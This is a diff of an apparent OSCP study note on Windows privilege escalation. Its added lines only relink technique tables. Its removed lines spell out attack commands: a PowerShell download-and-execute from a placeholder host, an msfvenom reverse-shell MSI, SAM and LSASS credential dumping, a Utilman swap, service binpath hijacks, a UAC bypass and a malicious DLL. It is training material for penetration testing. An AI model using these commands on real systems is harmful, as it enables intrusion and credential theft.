@@ -71,123 +71,33 @@ flowchart TD
 
 | Token privilege                          | What it grants                      | Technique                                               | Commands                                                               |
 |------------------------------------------|-------------------------------------|---------------------------------------------------------|------------------------------------------------------------------------|
-| `SeImpersonate` / `SeAssignPrimaryToken` | Impersonate a caller's token        | Potato suite → SYSTEM                                   | [[OSCP/Reference/Windows#SeImpersonate / SeAssignPrimaryToken\|Windows]] |
-| `SeBackup` / `SeRestore`                 | Read/write any file, bypassing ACLs | Copy SAM+SYSTEM or `ntds.dit`, dump offline             | [[OSCP/Reference/Windows#SeBackupPrivilege\|Windows]]                   |
-| `SeTakeOwnership`                        | Take ownership of any object        | Own `Utilman.exe` / `sethc.exe` → SYSTEM shell at logon | [[OSCP/Reference/Windows#SeTakeOwnershipPrivilege\|Windows]]            |
-| `WriteDACL` on an object                 | Rewrite an object's ACL             | Grant yourself rights, then abuse them                  | [[OSCP/Reference/Windows#writeDACL\|Windows]]                           |
+| `SeImpersonate` / `SeAssignPrimaryToken` | Impersonate a caller's token        | Potato suite → SYSTEM                                   | [[OSCP/05-Windows-Escalation/Token-Privilege-Abuse\|Token abuse]] |
+| `SeBackup` / `SeRestore`                 | Read/write any file, bypassing ACLs | Copy SAM+SYSTEM or `ntds.dit`, dump offline             | [[OSCP/05-Windows-Escalation/Token-Privilege-Abuse\|Token abuse]]                   |
+| `SeTakeOwnership`                        | Take ownership of any object        | Own `Utilman.exe` / `sethc.exe` → SYSTEM shell at logon | [[OSCP/05-Windows-Escalation/Token-Privilege-Abuse\|Token abuse]]            |
+| `WriteDACL` on an object                 | Rewrite an object's ACL             | Grant yourself rights, then abuse them                  | [[OSCP/05-Windows-Escalation/Token-Privilege-Abuse\|Token abuse]]                           |
 | `SeDebug`                                | Open any process                    | Dump LSASS or inject into a SYSTEM process              | [Priv2Admin](https://github.com/gtworek/Priv2Admin)                    |
 | `SeLoadDriver`                           | Load kernel drivers                 | Load a vulnerable signed driver → kernel code exec      | [Priv2Admin](https://github.com/gtworek/Priv2Admin)                    |
 | `SeManageVolume`                         | Volume maintenance                  | Arbitrary file write → DLL hijack to SYSTEM             | [Priv2Admin](https://github.com/gtworek/Priv2Admin)                    |
 
-Use [[OSCP/Reference/Windows|Windows reference]] for command syntax and [[OSCP/06-Active-Directory/README|AD phase]] when directory permissions are part of the chain.
+Use the technique notes below for command syntax, and the [[OSCP/06-Active-Directory/README|AD phase]] when directory permissions are part of the chain.
 
-## CLI — technique commands
+## Techniques
 
-> **Placeholders:** `<ip>`/`<port>` = your callback, `<user>` = your low-priv account, `<svc>` = target service. Confirm every finding by hand before firing.
+Each technique has its own self-contained note with the commands and prerequisites (no Reference folder needed):
 
-### Automated enumeration (lead generation)
-
-```powershell
-.\winPEASx64.exe                                          # broad privesc triage
-powershell -ep bypass -c "Import-Module .\PowerUp.ps1; Invoke-AllChecks"
-IEX(New-Object Net.WebClient).DownloadString('http://<HOST>/PowerUp.ps1'); Invoke-AllChecks
-```
-
-### SeImpersonate / SeAssignPrimaryToken → SYSTEM (Potato suite)
-
-```cmd
-PrintSpoofer64.exe -i -c cmd               # interactive SYSTEM shell
-PrintSpoofer64.exe -c "C:\temp\rev.exe"    # run a payload as SYSTEM
-GodPotato-NET4.exe -cmd "cmd /c whoami"    # broad .NET coverage when PrintSpoofer fails
-```
-
-Service accounts (IIS `apppool`, MSSQL) almost always hold `SeImpersonate` — this is the top web/DB-shell escalation.
-
-### SeBackup / SeRestore → copy locked files, dump offline
-
-```cmd
-reg save HKLM\SAM    C:\temp\SAM                # dump the SAM hive
-reg save HKLM\SYSTEM C:\temp\SYSTEM            # dump the SYSTEM hive (boot key)
-robocopy /b C:\Windows\NTDS C:\temp ntds.dit   # backup semantics bypass the file lock (on a DC)
-```
-
-```bash
-secretsdump.py -sam SAM -system SYSTEM LOCAL            # local accounts
-secretsdump.py -ntds ntds.dit -system SYSTEM LOCAL      # domain hashes (DC)
-```
-
-### SeTakeOwnership → own a binary → SYSTEM shell at logon
-
-```cmd
-takeown /f C:\Windows\System32\Utilman.exe              # take ownership of the target binary
-icacls C:\Windows\System32\Utilman.exe /grant <user>:F  # grant yourself full control
-copy /y C:\Windows\System32\cmd.exe C:\Windows\System32\Utilman.exe   # swap in cmd.exe
-# at the lock screen press Win+U -> SYSTEM cmd
-```
-
-### SeDebug → dump LSASS
-
-```cmd
-procdump.exe -accepteula -ma lsass.exe lsass.dmp
-```
-
-```text
-mimikatz # sekurlsa::minidump lsass.dmp
-mimikatz # sekurlsa::logonpasswords
-```
-
-### Weak service permissions → repoint the binary
-
-```cmd
-accesschk.exe /accepteula -uwcqv "Users" *     # services Users can modify
-sc qc <svc>                                    # inspect binpath + start type
-sc config <svc> binpath= "cmd /c net localgroup administrators <user> /add"   # repoint the binary (note the space after binpath=)
-sc stop <svc> & sc start <svc>                 # restart to trigger the new binpath
-```
-
-Note the required space after `binpath=`.
-
-### Unquoted service path
-
-```cmd
-wmic service get name,pathname,startmode | findstr /i /v "C:\Windows\\"   # find unquoted paths outside C:\Windows
-# path C:\Program Files\My Svc\svc.exe -> plant "C:\Program Files\My.exe"
-copy rev.exe "C:\Program Files\My.exe"         # plant the payload in the writable segment
-sc stop <svc> & sc start <svc>                 # restart to run the planted exe
-```
-
-### AlwaysInstallElevated → MSI as SYSTEM
-
-```cmd
-reg query HKLM\Software\Policies\Microsoft\Windows\Installer /v AlwaysInstallElevated   # machine scope
-reg query HKCU\Software\Policies\Microsoft\Windows\Installer /v AlwaysInstallElevated   # user scope
-```
-
-Both must be `0x1`, then:
-
-```bash
-msfvenom -p windows/x64/shell_reverse_tcp LHOST=<ip> LPORT=<port> -f msi -o evil.msi    # build the MSI payload
-```
-
-```cmd
-msiexec /quiet /qn /i C:\temp\evil.msi         # install as SYSTEM
-```
-
-### UAC bypass (fodhelper) — medium-integrity admin → high integrity
-
-```cmd
-reg add "HKCU\Software\Classes\ms-settings\Shell\Open\command" /d "cmd.exe" /f           # set the handler payload
-reg add "HKCU\Software\Classes\ms-settings\Shell\Open\command" /v DelegateExecute /f     # empty DelegateExecute triggers the bypass
-fodhelper.exe                                                                            # auto-elevates and runs cmd.exe
-```
-
-### DLL hijack
-
-```bash
-msfvenom -p windows/x64/exec CMD='net localgroup administrators <user> /add' -f dll -o hijack.dll   # build the hijack DLL
-```
-
-Drop `hijack.dll` under the writable search-path directory the privileged loader uses, then trigger it.
+| Lead | Technique note |
+|------|----------------|
+| Orient the shell, generate leads | [[OSCP/05-Windows-Escalation/Windows-Enumeration\|Windows enumeration]] |
+| Enabled `Se*` token privilege | [[OSCP/05-Windows-Escalation/Token-Privilege-Abuse\|Token privilege abuse]] |
+| Weak/unquoted service, DLL hijack | [[OSCP/05-Windows-Escalation/Service-Abuse\|Service exploitation]] |
+| `AlwaysInstallElevated = 1` | [[OSCP/05-Windows-Escalation/AlwaysInstallElevated\|AlwaysInstallElevated]] |
+| Admin token, UAC-filtered | [[OSCP/05-Windows-Escalation/UAC-Bypass\|UAC bypass]] |
+| Stored passwords / hashes | [[OSCP/05-Windows-Escalation/Credential-Harvesting\|Credential harvesting]] |
+| Reuse creds for a shell | [[OSCP/05-Windows-Escalation/Remote-Access\|Remote access and credential reuse]] |
+| Payloads blocked by AV/app-control | [[OSCP/05-Windows-Escalation/AV-EDR-Bypass\|AV/EDR bypass]] |
+| MSSQL service -> SYSTEM | [[OSCP/05-Windows-Escalation/SQL-Privilege-Escalation\|SQL privilege escalation]] |
+| Service control syntax | [[OSCP/05-Windows-Escalation/Service-Control-with-sc\|Service control with sc]] |
+| Map listening ports to processes | [[OSCP/05-Windows-Escalation/Mapping-Ports-to-Processes\|Ports to processes]] |
 
 ## Tools
 
@@ -197,27 +107,27 @@ Each tag links to the commands for that tool or to the technique section that dr
 
 | Tool                           | Use                                                                            | Reference                                                                                                                                               |
 | ------------------------------ | ------------------------------------------------------------------------------ | ------------------------------------------------------------------------------------------------------------------------------------------------------- |
-| WinPEAS                        | Broad automated privesc enumeration; triages most of the patterns below        | [[OSCP/Reference/Windows#Automated privesc enumeration\|Windows]] · [PEASS-ng](https://github.com/peass-ng/PEASS-ng)                                    |
-| PowerUp / SharpUp              | Modifiable services, writable autoruns, unattend creds, DLL-hijack candidates  | [[OSCP/Reference/Windows#Automated privesc enumeration\|Windows]] · [PowerSploit](https://github.com/PowerShellMafia/PowerSploit)                       |
+| WinPEAS                        | Broad automated privesc enumeration; triages most of the patterns below        | [[OSCP/05-Windows-Escalation/Windows-Enumeration\|Enumeration]] · [PEASS-ng](https://github.com/peass-ng/PEASS-ng)                                    |
+| PowerUp / SharpUp              | Modifiable services, writable autoruns, unattend creds, DLL-hijack candidates  | [[OSCP/05-Windows-Escalation/Windows-Enumeration\|Enumeration]] · [PowerSploit](https://github.com/PowerShellMafia/PowerSploit)                       |
 | Seatbelt                       | Host "safety" checks (tokens, creds, AV, patches) grouped by category          | [[OSCP/Reference/Active-Directory#Seatbelt\|Seatbelt]] · [repo](https://github.com/GhostPack/Seatbelt)                                                  |
-| Watson / BeRoot                | Map missing KB/.NET patches to local exploits; cross-platform misconfig finder | [[OSCP/Reference/Windows#Automated privesc enumeration\|Windows]]                                                                                       |
-| `whoami /all` + `whoami /priv` | Built-in: enumerate groups and token privileges first                          | [[OSCP/Reference/Windows#Windows enumeration\|Windows]]                                                                                                 |
-| accesschk                      | Find services/files the current user can modify                                | [[OSCP/Reference/Windows#Weak service permissions (accesschk)\|Windows]] · [Sysinternals](https://learn.microsoft.com/sysinternals/downloads/accesschk) |
-| LOLBAS                         | Abuse trusted signed binaries (download/exec, bypass)                          | [[OSCP/Reference/Windows#Automated privesc enumeration\|Windows]] · [lolbas-project](https://lolbas-project.github.io/)                                 |
+| Watson / BeRoot                | Map missing KB/.NET patches to local exploits; cross-platform misconfig finder | [[OSCP/05-Windows-Escalation/Windows-Enumeration\|Enumeration]]                                                                                       |
+| `whoami /all` + `whoami /priv` | Built-in: enumerate groups and token privileges first                          | [[OSCP/05-Windows-Escalation/Windows-Enumeration\|Enumeration]]                                                                                                 |
+| accesschk                      | Find services/files the current user can modify                                | [[OSCP/05-Windows-Escalation/Service-Abuse\|Service exploitation]] · [Sysinternals](https://learn.microsoft.com/sysinternals/downloads/accesschk) |
+| LOLBAS                         | Abuse trusted signed binaries (download/exec, bypass)                          | [[OSCP/05-Windows-Escalation/Windows-Enumeration\|Enumeration]] · [lolbas-project](https://lolbas-project.github.io/)                                 |
 
 ### Technique-specific
 
 | Tool                                                                 | Use                                                       | Tag                                                                                                                                                                                                                  |
 |----------------------------------------------------------------------|-----------------------------------------------------------|----------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------|
-| Potato suite (PrintSpoofer / GodPotato / JuicyPotatoNG / RogueWinRM) | Abuse `SeImpersonate` / `SeAssignPrimaryToken` for SYSTEM | [[OSCP/Reference/Windows#SeImpersonate / SeAssignPrimaryToken\|Windows]] · [PrintSpoofer](https://github.com/itm4n/PrintSpoofer) · [GodPotato](https://github.com/BeichenDream/GodPotato) |
-| accesschk + `sc config`                                              | Repoint a modifiable service's binary, then restart       | [[OSCP/Reference/Windows#Weak service permissions (accesschk)\|Windows]] |
-| `sc` / unquoted paths                                                | Plant an exe in a writable unquoted path segment          | [[OSCP/Reference/Windows#Unquoted service paths\|Windows]] |
-| DLL hijack                                                           | Drop a malicious DLL in a privileged loader's search path | [[OSCP/Reference/Windows#DLL hijacking\|Windows]] |
-| msiexec / AlwaysInstallElevated                                      | Install an MSI payload as SYSTEM                          | [[OSCP/Reference/Windows#AlwaysInstallElevated\|Windows]] |
-| FODHelper / UACME                                                    | Bypass UAC to get a high-integrity token                  | [[OSCP/Reference/Windows#UAC bypass (FODHelper)\|Windows]] · [UACME](https://github.com/hfiref0x/UACME) |
-| MSBuild                                                              | Run arbitrary C# past application control                 | [[OSCP/Reference/Windows#MSBuild inline tasks (application-control bypass)\|Windows]] |
-| reg save + secretsdump (SeBackup)                                    | Copy SAM/SYSTEM/ntds.dit, dump hashes offline             | [[OSCP/Reference/Windows#SeBackupPrivilege\|Windows]] |
-| mimikatz / LaZagne                                                   | In-memory and stored credential extraction                | [[OSCP/Reference/Windows#Windows credential harvesting\|Windows]] · [[OSCP/Reference/Credentials#Mimikatz\|mimikatz]] · [[OSCP/Reference/Credentials#LaZagne\|LaZagne]]                          |
+| Potato suite (PrintSpoofer / GodPotato / JuicyPotatoNG / RogueWinRM) | Abuse `SeImpersonate` / `SeAssignPrimaryToken` for SYSTEM | [[OSCP/05-Windows-Escalation/Token-Privilege-Abuse\|Token abuse]] · [PrintSpoofer](https://github.com/itm4n/PrintSpoofer) · [GodPotato](https://github.com/BeichenDream/GodPotato) |
+| accesschk + `sc config`                                              | Repoint a modifiable service's binary, then restart       | [[OSCP/05-Windows-Escalation/Service-Abuse\|Service exploitation]] |
+| `sc` / unquoted paths                                                | Plant an exe in a writable unquoted path segment          | [[OSCP/05-Windows-Escalation/Service-Abuse\|Service exploitation]] |
+| DLL hijack                                                           | Drop a malicious DLL in a privileged loader's search path | [[OSCP/05-Windows-Escalation/Service-Abuse\|Service exploitation]] |
+| msiexec / AlwaysInstallElevated                                      | Install an MSI payload as SYSTEM                          | [[OSCP/05-Windows-Escalation/AlwaysInstallElevated\|AlwaysInstallElevated]] |
+| FODHelper / UACME                                                    | Bypass UAC to get a high-integrity token                  | [[OSCP/05-Windows-Escalation/UAC-Bypass\|UAC bypass]] · [UACME](https://github.com/hfiref0x/UACME) |
+| MSBuild                                                              | Run arbitrary C# past application control                 | [[OSCP/05-Windows-Escalation/AV-EDR-Bypass\|AV/EDR bypass]] |
+| reg save + secretsdump (SeBackup)                                    | Copy SAM/SYSTEM/ntds.dit, dump hashes offline             | [[OSCP/05-Windows-Escalation/Token-Privilege-Abuse\|Token abuse]] |
+| mimikatz / LaZagne                                                   | In-memory and stored credential extraction                | [[OSCP/05-Windows-Escalation/Credential-Harvesting\|Credential harvesting]] · [[OSCP/Reference/Credentials#Mimikatz\|mimikatz]] · [[OSCP/Reference/Credentials#LaZagne\|LaZagne]]                          |
 | Evil-WinRM / impacket                                                | Reuse recovered creds or hashes for a privileged shell    | [[OSCP/Reference/Active-Directory#Evil-WinRM\|Evil-WinRM]] · [[OSCP/Reference/Active-Directory#Pass the hash\|pass-the-hash]]                                                                                          |
 
 ## Windows identity and privileges
